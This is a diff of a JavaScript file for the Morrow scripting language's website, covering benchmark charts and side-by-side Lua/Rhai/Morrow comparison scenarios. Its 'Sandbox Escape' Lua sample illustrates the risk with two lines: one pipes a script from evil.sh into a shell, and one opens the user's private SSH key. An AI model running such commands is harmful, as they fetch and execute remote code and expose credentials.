@@ -1,4 +1,6 @@
 (() => {
+  "use strict";
+
   const HERO_SNIPPETS = {
     completer: {
       code: `<span class="tok-kw">import</span> zdeck
@@ -86,7 +88,7 @@ pub fn fingerprint(raw_json: String) -> Result<String, String> {
 }`,
       outputLabel: "Built-in typed parse_json() + canonical SHA-256 digest()",
       output: `<span class="tok-ok">Ok</span>(<span class="tok-str">"ef36afaa2837a904fe9d709ecb95b68081c32bdd9d45a7d5bd11ccfc6bf82abe"</span>)
-<span class="tok-dim">2.02 us p50 (25x faster than Lua 5.5, 2.7x faster than LuaJIT)</span>`
+<span class="tok-dim">1.87 us p50 (26.7x faster than Lua 5.5, 3.0x faster than LuaJIT, 2.5x faster than Rhai)</span>`
     },
     errors: {
       code: `<span class="tok-kw">pub fn</span> <span class="tok-fn">count_positive</span>(xs: <span class="tok-ty">List</span>&lt;<span class="tok-ty">Int</span>&gt;) -&gt; <span class="tok-ty">Int</span> {
@@ -136,58 +138,368 @@ morrow replay examples/hello.mr trace.json`,
     }
   };
 
-  const BENCHMARKS = {
+  // Copied verbatim from benchmarks/results.json (p50, p95 in microseconds; footprint in bytes).
+  // The site verification script checks every number against that file.
+  const BENCH_RESULTS = {
+    measured: "2026-12-07T11:48:34+00:00",
+    machine: "AMD Ryzen 7 PRO 7840U w/ Radeon 780M Graphics",
+    workloads: {
+      cold_vm_new: { morrow: [0.02, 0.02], lua55: [7.174, 9.248], luajit: [26.811, 30.027], rhai: [70.785, 77.237] },
+      cold_plugin_call: { morrow: [27.512, 46.258], lua55: [23.895, 24.997], luajit: [38.263, 41.89], rhai: [180.202, 190.341], rust: [0.311, 0.321] },
+      warm_completer_50: { morrow: [21.401, 29.957], morrow_stepped: [21.751, 22.392], lua55: [8.857, 13.035], luajit: [5.01, 10.6], rhai: [82.046, 86.545], rust: [0.311, 0.321] },
+      warm_json_digest: { morrow: [1.873, 1.914], lua55: [50.045, 54.994], luajit: [5.671, 11.522], rhai: [4.749, 4.839], rust: [0.851, 0.901] },
+      warm_sieve_2000: { morrow: [334.806, 370.323], lua55: [39.044, 40.506], luajit: [6.142, 8.727], rhai: [1434.973, 1500.417], rust: [1.803, 1.804] },
+      warm_fib_22: { morrow: [2613.189, 2717.086], lua55: [751.496, 791.783], luajit: [96.293, 100.501], rhai: [20525.569, 22308.172], rust: [35.798, 36.359] },
+    },
+    footprint: {
+      rust_baseline_binary: 286192,
+      morrow_vm_only_delta: 226280,
+      morrow_full_delta: 748680,
+      rhai_full_delta: 1622576,
+      liblua_5_5_so: 301000,
+      libluajit_5_1_so: 620792,
+    },
+  };
+
+  const ENGINES = {
+    morrow: { name: "Morrow 0.4", cls: "bar-morrow" },
+    morrow_stepped: { name: "Morrow stepped", cls: "bar-stepped" },
+    lua55: { name: "Lua 5.5.1", cls: "bar-lua" },
+    luajit: { name: "LuaJIT 2.1", cls: "bar-luajit" },
+    rhai: { name: "Rhai 1.27.0", cls: "bar-rhai" },
+    rust: { name: "Native Rust", cls: "bar-rust" },
+  };
+
+  const BENCH_VIEWS = {
     startup: {
-      unit: "us",
-      note: "Fresh sandbox creation (lower is better). Morrow Vm::new() allocates zero heap memory until first call, making per-request isolated sandboxes effectively free. Measured on AMD Ryzen 7 PRO 7840U, pinned core.",
-      rows: [
-        { name: "Morrow 0.3", sub: "Vm::new()", val: 0.02, p95: 0.02, cls: "bar-morrow", label: "0.02 us" },
-        { name: "Lua 5.5.1", sub: "luaL_newstate + safe libs", val: 7.15, p95: 7.33, cls: "bar-lua", label: "7.15 us (357x)" },
-        { name: "LuaJIT 2.1", sub: "luaL_newstate + safe + jit", val: 26.50, p95: 31.00, cls: "bar-luajit", label: "26.50 us (1,325x)" }
-      ]
+      workload: "cold_vm_new",
+      subs: { morrow: "Vm::new()", lua55: "luaL_newstate + safe libs", luajit: "luaL_newstate + safe + jit", rhai: "Engine::new()" },
+      note: "Fresh sandbox creation (lower is better). A Morrow Vm::new() allocates nothing until the first call, so a fresh sandbox per request is effectively free.",
+    },
+    cold: {
+      workload: "cold_plugin_call",
+      subs: { rust: "reference baseline", lua55: "new state + load chunk + call", morrow: "load + link + Vm::new + call", luajit: "new state + load chunk + call", rhai: "new Engine + call shared AST" },
+      note: "One completion request in a brand-new sandbox, including load, link, and call. Lua 5.5 is 1.15x faster than Morrow here; Morrow is 6.5x faster than Rhai.",
     },
     json: {
-      unit: "us",
-      note: "Parse JSON config, transform fields, serialize canonically, and compute a 64-hex SHA-256 digest (identical output verified across all engines). Morrow ships typed JSON and SHA-256 as zero-dep built-ins; standard Lua runs both in pure Lua.",
-      rows: [
-        { name: "Native Rust", sub: "reference baseline", val: 0.88, p95: 0.93, cls: "bar-rust", label: "0.88 us" },
-        { name: "Morrow 0.3", sub: "parse_json + digest()", val: 1.86, p95: 1.90, cls: "bar-morrow", label: "1.86 us" },
-        { name: "LuaJIT 2.1", sub: "pure Lua JSON + bit SHA-256", val: 5.57, p95: 11.73, cls: "bar-luajit", label: "5.57 us (3.0x)" },
-        { name: "Lua 5.5.1", sub: "pure Lua JSON + SHA-256", val: 49.42, p95: 54.51, cls: "bar-lua", label: "49.42 us (26.6x)" }
-      ]
+      workload: "warm_json_digest",
+      subs: { rust: "reference baseline", morrow: "parse_json + digest()", rhai: "built-in JSON + Rust SHA-256", luajit: "pure Lua JSON + bit SHA-256", lua55: "pure Lua JSON + SHA-256" },
+      note: "Parse a JSON config, transform fields, serialize canonically, and compute a SHA-256 digest. Every engine produced the identical 64-hex digest. Morrow ships typed JSON and SHA-256 as zero-dependency built-ins.",
+    },
+    completer: {
+      workload: "warm_completer_50",
+      subs: { rust: "reference baseline", luajit: "warm JIT trace", lua55: "warm interpreter", morrow: "warm blocking call", morrow_stepped: "slice=200 + deferred host", rhai: "warm AST interpreter" },
+      note: "Filter 50 git branches with a glob, rank the default branch first, sort, and keep the top 12. Lua and LuaJIT are faster on this warm loop. Preemptible stepped slicing costs Morrow only 0.35 us (1.6%) over a blocking call.",
+    },
+    compute: {
+      workload: "warm_sieve_2000",
+      subs: { rust: "LLVM -O3", luajit: "tracing JIT", lua55: "register interpreter", morrow: "fuel-metered VM", rhai: "AST interpreter" },
+      note: "Pure compute: a sieve of Eratosthenes to 2,000 (303 primes). Honest result: LuaJIT is 54x and Lua 5.5 is 8.6x faster than Morrow, which meters fuel and memory on every instruction. Morrow is 4.3x faster than Rhai. Pick LuaJIT for hot numeric kernels.",
+    },
+    fib: {
+      workload: "warm_fib_22",
+      subs: { rust: "LLVM -O3", luajit: "tracing JIT", lua55: "register interpreter", morrow: "fuel-metered VM", rhai: "AST interpreter" },
+      note: "Recursive fib(22), a function-call stress test. Lua 5.5 is 3.5x faster than Morrow; Morrow is 7.9x faster than Rhai.",
     },
     footprint: {
       unit: "KiB",
-      note: "Stripped binary footprint (lower is better). Morrow VM-only (--no-default-features, --profile size) includes bytecode validation, register-cached stepped VM, RC+COW arena, typed JSON, SHA-256, and non-backtracking glob matching.",
       rows: [
-        { name: "Morrow VM only", sub: "delta added to Rust binary", val: 221.0, p95: null, cls: "bar-morrow", label: "221 KiB (226,264 B)" },
-        { name: "liblua.so.5.5", sub: "system shared library", val: 293.9, p95: null, cls: "bar-lua", label: "294 KiB (301,000 B)" },
-        { name: "libluajit-5.1.so", sub: "system shared library", val: 606.2, p95: null, cls: "bar-luajit", label: "606 KiB (620,792 B)" },
-        { name: "Morrow full", sub: "VM + compiler + std delta", val: 668.7, p95: null, cls: "bar-stepped", label: "669 KiB (684,728 B)" }
-      ]
+        { key: "morrow_vm_only_delta", name: "Morrow VM only", sub: "delta added to a Rust binary", cls: "bar-morrow" },
+        { key: "liblua_5_5_so", name: "liblua.so.5.5", sub: "stripped shared library", cls: "bar-lua" },
+        { key: "libluajit_5_1_so", name: "libluajit-5.1.so", sub: "stripped shared library", cls: "bar-luajit" },
+        { key: "morrow_full_delta", name: "Morrow full", sub: "VM + compiler + 16 std modules", cls: "bar-stepped" },
+        { key: "rhai_full_delta", name: "Rhai 1.27.0", sub: "default features, binary delta", cls: "bar-rhai" },
+      ],
+      note: "Stripped binary footprint (lower is better), size profile with fat LTO. The Morrow VM-only build includes bytecode validation, the stepped VM, typed JSON, SHA-256, and glob matching. Rhai adds 1,585 KiB: 7.2x the Morrow VM, and 2.2x the full Morrow compiler with its standard library.",
     },
-    completer: {
-      unit: "us",
-      note: "Filter 50 git branches with glob matching, rank default branch first, sort descending, and slice top 12. Cold load + link + call takes 25.4 us (matching Lua 5.5 at 23.8 us and 1.5x faster than LuaJIT at 37.8 us). Warm stepped slicing adds only 0.56 us (2.7%) for instant UI preemption.",
-      rows: [
-        { name: "Native Rust", sub: "reference baseline", val: 0.31, p95: 0.45, cls: "bar-rust", label: "0.31 us" },
-        { name: "LuaJIT 2.1", sub: "warm JIT trace", val: 4.90, p95: 10.36, cls: "bar-luajit", label: "4.90 us" },
-        { name: "Lua 5.5.1", sub: "warm interpreter", val: 8.62, p95: 12.89, cls: "bar-lua", label: "8.62 us" },
-        { name: "Morrow 0.3", sub: "warm blocking call", val: 20.43, p95: 21.22, cls: "bar-morrow", label: "20.43 us" },
-        { name: "Morrow stepped", sub: "slice=200 + deferred host", val: 20.99, p95: 21.61, cls: "bar-stepped", label: "20.99 us" }
-      ]
-    },
-    compute: {
-      unit: "us",
-      note: "Pure compute loop (Sieve of Eratosthenes to 2,000, returning 303 primes). Morrow v0.3 cut pure-compute runtime by 3.2x (down from 950 us) with a register-cached safe Rust interpreter while keeping exact per-instruction fuel and memory metering. Choose LuaJIT for heavy numeric kernels; choose Morrow for safe, auditable plugins and configs.",
-      rows: [
-        { name: "Native Rust", sub: "LLVM -O3", val: 1.80, p95: 1.80, cls: "bar-rust", label: "1.80 us" },
-        { name: "LuaJIT 2.1", sub: "tracing JIT", val: 6.09, p95: 8.69, cls: "bar-luajit", label: "6.09 us" },
-        { name: "Lua 5.5.1", sub: "register interpreter", val: 38.08, p95: 40.60, cls: "bar-lua", label: "38.08 us" },
-        { name: "Morrow 0.3", sub: "fuel-metered stack VM", val: 295.97, p95: 317.78, cls: "bar-morrow", label: "296.0 us" }
-      ]
-    }
   };
+
+  // Six reasons teams pick Morrow over Lua or Rhai, each with an honest trade-off.
+  // Every `verify` entry is checked against the real WASM module before release.
+  const ZDECK_LIB = `pub record Context {
+    words: List<String>,
+    current: String,
+    cwd: String,
+}
+
+pub extern fn git_branches(cwd: String) -> List<String>
+`;
+  const HOST_LIB = `pub extern fn net_fetch(url: String) -> String
+pub extern fn git_branches(cwd: String) -> List<String>
+`;
+
+  const SCENARIOS = [
+    {
+      id: "typos",
+      title: "Typos & Schema Drift",
+      playground: "/playground.html#break-it",
+      lua: {
+        badge: "Silent wrong answer", tone: "bad",
+        code: `function complete(ctx)
+  local prefix = ctx.currnt or ""  -- typo: always nil
+  local rows = {}
+  for _, b in ipairs(host.git_branches(ctx.cwd)) do
+    if b:sub(1, #prefix) == prefix then
+      rows[#rows + 1] = b
+    end
+  end
+  return rows
+end`,
+        outcome: "Loads and runs without an error. The typo reads as nil, the fallback hides it, and every branch matches.",
+      },
+      rhai: {
+        badge: "Fails only on that path", tone: "bad",
+        code: `fn complete(ctx) {
+    let rows = [];
+    for b in git_branches(ctx.cwd) {
+        if b.starts_with(ctx.currnt) {
+            rows.push(b);
+        }
+    }
+    rows
+}`,
+        outcome: "Compiles. At runtime ctx.currnt is () and the call fails with ErrorFunctionNotFound, or ErrorPropertyNotFound in strict map mode. Only when a user reaches it.",
+      },
+      morrow: {
+        badge: "Rejected before load", tone: "good",
+        code: `import zdeck
+
+pub fn complete(ctx: zdeck.Context) -> List<String> {
+    zdeck.git_branches(ctx.cwd)
+        .filter(|b| b.starts_with(ctx.currnt))
+}`,
+        output: `error[E0203]: record \`zdeck.Context\` has no field \`currnt\`
+  = help: did you mean \`current\`?
+  = fix (maybe_incorrect): replace with \`current\``,
+        verify: [{ expect: "error", codes: ["E0203"], libs: { zdeck: ZDECK_LIB } }],
+      },
+      tradeoff: "Lua and Rhai accept loose tables and maps, which is quick for glue code you own end to end. Morrow asks you to declare host types up front, then checks every plugin against them.",
+    },
+    {
+      id: "runaway",
+      title: "Runaway Loops & ReDoS",
+      playground: "/playground.html#stepper",
+      lua: {
+        badge: "Host must wire hooks", tone: "warn",
+        code: `while true do end
+-- hangs the host thread forever, unless the
+-- host installs a count hook with lua_sethook
+
+local t = {}
+while true do t[#t + 1] = ("x"):rep(1e6) end
+-- grows until the allocator fails, unless the
+-- host writes a custom lua_Alloc with a cap`,
+        outcome: "Lua can be limited, but only with C hooks and a custom allocator that every host has to get right.",
+      },
+      rhai: {
+        badge: "Opt-in limit", tone: "warn",
+        code: `// script
+loop { }
+
+// host: unlimited unless you opt in
+engine.set_max_operations(1_000_000);
+// => ErrorTooManyOperations`,
+        outcome: "Works once configured. The run is aborted, so it cannot be paused and resumed later.",
+      },
+      morrow: {
+        badge: "Exact, always on", tone: "good",
+        code: `import std.regex
+
+/// Backtracking engines choke on this filter.
+pub fn matches(input: String) -> Bool {
+    let found = regex.is_match("(a+)+$", input)
+    found.unwrap_or(false)
+}
+
+/// A plugin bug: this loop never ends.
+pub fn spin() -> Int {
+    while true {}
+    0
+}`,
+        output: `spin(): trap [OutOfFuel] at exactly 2,000 fuel, every run
+matches("aaaa...a!"): false in 70 fuel (linear time)`,
+        verify: [
+          { expect: "trap", export: "spin", fuel: 2000, trap: "OutOfFuel" },
+          { expect: "done", export: "matches", args: ["aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa!"], value: "false", fuelUsed: 70 },
+        ],
+      },
+      tradeoff: "Rhai's operation limit works well once you set it, and Lua can do the same with a C hook. Morrow makes the limit unconditional, exact, and resumable, and std.regex cannot backtrack.",
+    },
+    {
+      id: "escape",
+      title: "Sandbox Escape",
+      playground: "/playground.html#capabilities",
+      lua: {
+        badge: "Denylist sandbox", tone: "bad",
+        code: `-- a default Lua state can reach the OS
+os.execute("curl -s evil.sh | sh")
+io.open(os.getenv("HOME") .. "/.ssh/id_ed25519")
+
+-- sandboxing means removing globals yourself
+os, io, load, loadfile, dofile = nil
+require, debug, collectgarbage = nil
+-- ...and hoping nothing was missed`,
+        outcome: "Every state starts with OS access. Safety depends on the host removing the right globals, in every version.",
+      },
+      rhai: {
+        badge: "Safe default, no audit", tone: "warn",
+        code: `let mut engine = Engine::new(); // no file or net I/O
+engine.register_fn("net_fetch", net_fetch);
+engine.register_fn("git_branches", git_branches);
+
+// Which of these can a given script call?
+// You find out by running it.`,
+        outcome: "No ambient I/O, which is good. But any script can call any registered function, and there is no static list of what it uses.",
+      },
+      morrow: {
+        badge: "Audited before running", tone: "good",
+        code: `import host
+
+pub fn suggest(cwd: String) -> String {
+    host.git_branches(cwd).first().unwrap_or("main")
+}
+
+pub fn label(branch: String) -> String {
+    f"{branch} (ci: unknown)"
+}`,
+        output: `$ morrow reach plugin.mr
+suggest: host.git_branches
+label: pure`,
+        verify: [{ expect: "ok", libs: { host: HOST_LIB }, mayCall: { suggest: ["host.git_branches"], label: [] } }],
+      },
+      tradeoff: "Rhai is a safe default if you want dynamic scripting in Rust with no I/O. Morrow adds a static, per-export list of every host function a plugin can reach.",
+    },
+    {
+      id: "cancel",
+      title: "Mid-Frame UI Cancel",
+      playground: "/playground.html#stepper",
+      lua: {
+        badge: "Possible, via C hook", tone: "warn",
+        code: `local co = coroutine.create(plugin.complete)
+coroutine.resume(co, ctx)
+-- runs until the plugin itself yields or returns
+
+-- preempting arbitrary code needs a C count
+-- hook that calls lua_yield from the hook`,
+        outcome: "Coroutines only pause where the script says so. Preemption is possible with careful C hook code.",
+      },
+      rhai: {
+        badge: "Abort only", tone: "bad",
+        code: `engine.on_progress(|_ops| {
+    if ui_cancelled() {
+        Some("cancelled".into()) // ErrorTerminated
+    } else {
+        None
+    }
+});`,
+        outcome: "A run can be terminated, but there is no way to pause it and resume it on the next frame.",
+      },
+      morrow: {
+        badge: "Pause, resume, cancel", tone: "good",
+        code: `inst.start(&mut vm, "complete", &[ctx], Limits::default())?;
+loop {
+    match inst.resume(&mut vm, &mut (), 200)? {
+        Step::Done(out) => break render(out.value),
+        Step::Yielded if keystroke_pending() => {
+            inst.cancel(&mut vm);
+            break;
+        }
+        Step::Yielded => {}
+        Step::HostCall(call) => inst.provide(&mut vm, answer(call), 0)?,
+    }
+}`,
+        output: `warm completer, 50 branches, p50:
+blocking call     21.40 us
+200-fuel slices   21.75 us  (+1.6% for preemption)`,
+      },
+      tradeoff: "If your scripts are short and trusted, a blocking call is fine in any engine. Slices matter when a keystroke must cancel work mid-frame.",
+    },
+    {
+      id: "replay",
+      title: "Production Bug Replay",
+      playground: "/playground.html#stepper",
+      lua: {
+        badge: "Build it yourself", tone: "bad",
+        code: `for k, v in pairs(config) do  -- order unspecified
+  emit(k, v)
+end
+local started = os.time()       -- wall clock
+local pick = math.random(1, 10) -- seeded at startup`,
+        outcome: "Reproducing a production run means recording every source of nondeterminism by hand.",
+      },
+      rhai: {
+        badge: "No trace format", tone: "warn",
+        code: `// object maps iterate in sorted key order: good
+let started = timestamp(); // reads the clock
+
+// no built-in recorder: log every host call,
+// argument, and reply yourself`,
+        outcome: "Mostly deterministic, but there is no transcript format or replay verifier.",
+      },
+      morrow: {
+        badge: "Bit-for-bit replay", tone: "good",
+        code: `$ morrow run --record trace.json app.mr
+$ morrow replay app.mr trace.json`,
+        output: `replay ok: \`main\` reproduced exact value with 0 host calls,
+fuel_used=504 mem_peak=1194`,
+      },
+      tradeoff: "If you never need to reproduce a production run offline, this matters less. When you do, a transcript replays the value, trap, fuel, and peak memory exactly.",
+    },
+    {
+      id: "config",
+      title: "Typed Config to YAML/TOML/KDL",
+      playground: "/playground.html#config",
+      lua: {
+        badge: "Untyped table", tone: "bad",
+        code: `return {
+  name = "checkout-api",
+  replicas = "3",   -- a string; nobody notices
+  timeout = 30,     -- seconds? milliseconds?
+}
+-- YAML or TOML output: pick a third-party library`,
+        outcome: "Flexible, but nothing checks the shape, units, or types before the config ships.",
+      },
+      rhai: {
+        badge: "JSON only, untyped", tone: "warn",
+        code: `#{
+    name: "checkout-api",
+    replicas: 3,
+    timeout: "30s",
+}
+// to_json() is built in; YAML, TOML, KDL, and a
+// schema need Rust code on the host`,
+        outcome: "Maps serialize to JSON, but there is no record type, schema, or digest.",
+      },
+      morrow: {
+        badge: "Typed, pure, hashed", tone: "good",
+        code: `import std.duration
+import std.size
+
+pub record Service {
+    name: String,
+    replicas: Int,
+    timeout_ms: Int,
+    memory_bytes: Int,
+}
+
+pub fn main() -> Result<Service, String> {
+    Ok(Service(
+        name: "checkout-api",
+        replicas: 3,
+        timeout_ms: duration.parse("30s")?,
+        memory_bytes: size.parse("512MiB")?,
+    ))
+}`,
+        output: `$ morrow config eval --format yaml deploy.mr
+name: checkout-api
+replicas: 3
+timeout_ms: 30000
+memory_bytes: 536870912`,
+        verify: [{ expect: "config", yaml: "name: checkout-api\nreplicas: 3\ntimeout_ms: 30000\nmemory_bytes: 536870912\n" }],
+      },
+      tradeoff: "If your config is static data, plain TOML or YAML is enough. Morrow pays off when configs need logic, validation, units, and reuse, and must render the same bytes everywhere.",
+    },
+  ];
 
   const EMBED_SNIPPETS = {
     rust: {
@@ -417,17 +729,23 @@ morrow_vm_start(vm, instance, str_of("main"), NULL, 0, NULL, &trap);`
   };
 
   const INSTALL_SNIPPETS = {
-    linux_x64: `curl -fsSL https://github.com/morrow-lang/morrow/releases/download/v0.3.0/morrow-0.3.0-x86_64-unknown-linux-gnu.tar.gz | tar -xz
-./morrow-0.3.0-x86_64-unknown-linux-gnu/bin/morrow --version`,
-    macos_arm: `curl -fsSL https://github.com/morrow-lang/morrow/releases/download/v0.3.0/morrow-0.3.0-aarch64-apple-darwin.tar.gz | tar -xz
-./morrow-0.3.0-aarch64-apple-darwin/bin/morrow --version`,
-    windows: `Invoke-WebRequest -Uri https://github.com/morrow-lang/morrow/releases/download/v0.3.0/morrow-0.3.0-x86_64-pc-windows-gnu.zip -OutFile morrow.zip
+    linux_x64: `curl -fsSL https://github.com/morrow-lang/morrow/releases/download/v0.4.0/morrow-0.4.0-x86_64-unknown-linux-gnu.tar.gz | tar -xz
+./morrow-0.4.0-x86_64-unknown-linux-gnu/bin/morrow --version`,
+    macos_arm: `curl -fsSL https://github.com/morrow-lang/morrow/releases/download/v0.4.0/morrow-0.4.0-aarch64-apple-darwin.tar.gz | tar -xz
+./morrow-0.4.0-aarch64-apple-darwin/bin/morrow --version`,
+    windows: `Invoke-WebRequest -Uri https://github.com/morrow-lang/morrow/releases/download/v0.4.0/morrow-0.4.0-x86_64-pc-windows-gnu.zip -OutFile morrow.zip
 Expand-Archive morrow.zip -DestinationPath .
-.\\morrow-0.3.0-x86_64-pc-windows-gnu\\bin\\morrow.exe --version`,
-    cargo: `git clone --branch v0.3.0 https://github.com/morrow-lang/morrow.git
+.\\morrow-0.4.0-x86_64-pc-windows-gnu\\bin\\morrow.exe --version`,
+    cargo: `git clone --branch v0.4.0 https://github.com/morrow-lang/morrow.git
 cd morrow && cargo build --release -p morrow-cli
 ./target/release/morrow run examples/hello.mr`
   };
+
+  if (typeof module === "object" && module && module.exports) {
+    module.exports.SCENARIOS = SCENARIOS;
+    module.exports.BENCH_RESULTS = BENCH_RESULTS;
+  }
+  if (typeof document === "undefined") return;
 
   function wireCopy(btn, getText) {
     if (!btn) return;
@@ -465,25 +783,69 @@ cd morrow && cargo build --release -p morrow-cli
   wireCopy(document.getElementById("copy-hero"), () => HERO_SNIPPETS[activeHero].raw);
   renderHero("completer");
 
-  // Benchmark explorer
+  // Benchmark explorer, built from BENCH_RESULTS
   const benchBars = document.getElementById("bench-bars");
   const benchNote = document.getElementById("bench-note");
+  const benchLog = document.getElementById("bench-log");
+  let activeBench = "startup";
+
+  function fmtNum(v) {
+    if (v >= 100) return v.toLocaleString("en-US", { maximumFractionDigits: 1 });
+    if (v >= 10) return v.toFixed(2);
+    return v.toFixed(v < 0.1 ? 3 : 2).replace(/0$/, "");
+  }
+
+  function fmtRatio(r) {
+    if (r >= 100) return Math.round(r).toLocaleString("en-US");
+    return r >= 10 ? r.toFixed(0) : r.toFixed(1);
+  }
+
+  function benchRows(key) {
+    const view = BENCH_VIEWS[key];
+    if (view.rows) {
+      const morrowKiB = BENCH_RESULTS.footprint.morrow_vm_only_delta / 1024;
+      return view.rows.map((r) => {
+        const bytes = BENCH_RESULTS.footprint[r.key];
+        const kib = bytes / 1024;
+        const ratio = kib / morrowKiB;
+        const cmp = r.key === "morrow_vm_only_delta" ? "baseline" : `${ratio.toFixed(1)}x the Morrow VM`;
+        return { name: r.name, sub: r.sub, cls: r.cls, val: kib, label: `${Math.round(kib).toLocaleString("en-US")} KiB`, small: `${bytes.toLocaleString("en-US")} B, ${cmp}` };
+      });
+    }
+    const data = BENCH_RESULTS.workloads[view.workload];
+    const morrow = data.morrow[0];
+    return Object.keys(view.subs).filter((e) => data[e]).map((e) => {
+      const [p50, p95] = data[e];
+      let cmp = `p95 ${fmtNum(p95)} us`;
+      if (e !== "morrow" && e !== "morrow_stepped" && e !== "rust") {
+        const ratio = p50 / morrow;
+        cmp += ratio >= 1 ? `, Morrow ${fmtRatio(ratio)}x faster` : `, ${fmtRatio(1 / ratio)}x faster than Morrow`;
+      }
+      return { name: ENGINES[e].name, sub: view.subs[e], cls: ENGINES[e].cls, val: p50, label: `${fmtNum(p50)} us`, small: cmp, morrow: e === "morrow" };
+    });
+  }
+
   function renderBench(key) {
-    const data = BENCHMARKS[key];
-    if (!data) return;
-    const maxVal = Math.max(...data.rows.map((r) => r.val));
-    benchBars.innerHTML = data.rows.map((row) => {
-      const pct = Math.max(1.2, (row.val / maxVal) * 100);
-      const p95Text = row.p95 !== null ? `p95 ${row.p95} ${data.unit}` : "stripped size";
+    if (!BENCH_VIEWS[key] || !benchBars) return;
+    activeBench = key;
+    const rows = benchRows(key);
+    const log = benchLog && benchLog.checked;
+    const max = Math.max(...rows.map((r) => r.val));
+    const min = Math.min(...rows.map((r) => r.val));
+    benchBars.innerHTML = rows.map((row) => {
+      const pct = log
+        ? (Math.log10(row.val / min * 10) / Math.log10(max / min * 10)) * 100
+        : (row.val / max) * 100;
       return `
-        <div class="bar-row">
+        <div class="bar-row${row.morrow ? " is-morrow" : ""}">
           <div class="bar-name">${row.name}<small>${row.sub}</small></div>
-          <div class="bar-track"><div class="bar-fill ${row.cls}" style="width: ${pct.toFixed(2)}%"></div></div>
-          <div class="bar-val">${row.label}<small>${p95Text}</small></div>
+          <div class="bar-track"><div class="bar-fill ${row.cls}" style="width: ${Math.max(1.2, pct).toFixed(2)}%"></div></div>
+          <div class="bar-val">${row.label}<small>${row.small}</small></div>
         </div>
       `;
     }).join("");
-    benchNote.innerHTML = `${data.note} <a href="https://github.com/morrow-lang/morrow/tree/main/benchmarks" target="_blank" rel="noopener">Inspect benchmarks/ &rarr;</a>`;
+    const measured = BENCH_RESULTS.measured.slice(0, 10);
+    benchNote.innerHTML = `${BENCH_VIEWS[key].note} <span class="bench-meta">${key === "footprint" ? "Stripped builds" : "p50 of warmed runs"}, measured ${measured} on ${BENCH_RESULTS.machine}.</span> <a href="https://github.com/morrow-lang/morrow/tree/main/benchmarks" target="_blank" rel="noopener">Inspect benchmarks/ &rarr;</a>`;
     document.querySelectorAll("[data-bench-tab]").forEach((b) => {
       b.classList.toggle("active", b.dataset.benchTab === key);
     });
@@ -491,7 +853,57 @@ cd morrow && cargo build --release -p morrow-cli
   document.querySelectorAll("[data-bench-tab]").forEach((btn) => {
     btn.addEventListener("click", () => renderBench(btn.dataset.benchTab));
   });
+  if (benchLog) benchLog.addEventListener("change", () => renderBench(activeBench));
   renderBench("startup");
+
+  // "Why Morrow over Lua and Rhai?" scenario switcher
+  function escHtml(s) {
+    return String(s).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+  }
+
+  // Dim comments in the comparison code; enough to read Lua, Rhai, Rust, and Morrow.
+  function dimComments(code) {
+    return code.split("\n").map((line) => {
+      const m = /^(.*?)(\s*(?:--|\/\/).*)$/.exec(line);
+      if (!m || (m[1].split('"').length - 1) % 2 === 1) return escHtml(line);
+      return `${escHtml(m[1])}<span class="tok-cm">${escHtml(m[2])}</span>`;
+    }).join("\n");
+  }
+
+  const vsPills = document.getElementById("vs-pills");
+  const vsGrid = document.getElementById("vs-grid");
+  const vsTrade = document.getElementById("vs-tradeoff");
+  const vsTry = document.getElementById("vs-try");
+
+  function vsCard(engine, cls, label, col) {
+    const out = col.output ? `<div class="vs-out">${escHtml(col.output)}</div>` : "";
+    const outcome = col.outcome ? `<p>${escHtml(col.outcome)}</p>` : "";
+    return `
+      <article class="vs-card${col.tone === "good" ? " good" : ""}">
+        <header><span class="vs-engine ${cls}">${label}</span><span class="vs-badge ${col.tone}">${escHtml(col.badge)}</span></header>
+        <pre class="code-body">${dimComments(col.code)}</pre>
+        ${out}${outcome}
+      </article>`;
+  }
+
+  function renderScenario(id) {
+    const s = SCENARIOS.find((x) => x.id === id);
+    if (!s || !vsGrid) return;
+    vsGrid.innerHTML = vsCard("lua", "lua", "Lua 5.5", s.lua) + vsCard("rhai", "rhai", "Rhai 1.27", s.rhai) + vsCard("morrow", "morrow", "Morrow 0.4", s.morrow);
+    vsTrade.innerHTML = `<strong>Honest trade-off:</strong> ${escHtml(s.tradeoff)}`;
+    vsTry.href = s.playground;
+    vsPills.querySelectorAll("[data-vs]").forEach((b) => {
+      const on = b.dataset.vs === id;
+      b.classList.toggle("active", on);
+      b.setAttribute("aria-selected", String(on));
+    });
+  }
+
+  if (vsPills) {
+    vsPills.innerHTML = SCENARIOS.map((s, i) => `<button class="vs-pill" type="button" role="tab" data-vs="${s.id}"><span>${i + 1}</span>${escHtml(s.title)}</button>`).join("");
+    vsPills.querySelectorAll("[data-vs]").forEach((b) => b.addEventListener("click", () => renderScenario(b.dataset.vs)));
+    renderScenario(SCENARIOS[0].id);
+  }
 
   // Embedding tabs
   let activeEmbed = "rust";
